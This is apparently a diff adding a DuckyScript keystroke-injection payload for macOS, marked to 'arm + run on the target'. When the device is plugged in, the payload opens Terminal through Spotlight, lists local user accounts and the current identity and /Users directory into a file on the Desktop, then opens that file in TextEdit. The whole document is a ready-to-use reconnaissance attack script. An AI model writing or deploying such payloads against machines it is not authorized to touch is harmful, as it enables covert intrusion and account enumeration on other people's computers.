@@ -1,0 +1,16 @@
+REM TITLE: Lists local user accounts to ~/Desktop/loki-recon/users.txt and opens it
+REM OS: macOS
+REM RISK: low - read only
+REM REQUIRES: macOS Terminal
+REM USAGE: arm + run on the target
+DELAY 600
+GUI SPACE
+DELAY 900
+STRING terminal
+ENTER
+DELAY 1600
+STRINGLN mkdir -p ~/Desktop/loki-recon
+STRINGLN dscl . list /Users | grep -v "^_" > ~/Desktop/loki-recon/users.txt
+STRINGLN id >> ~/Desktop/loki-recon/users.txt
+STRINGLN ls -la /Users >> ~/Desktop/loki-recon/users.txt
+STRINGLN open -a TextEdit ~/Desktop/loki-recon/users.txt
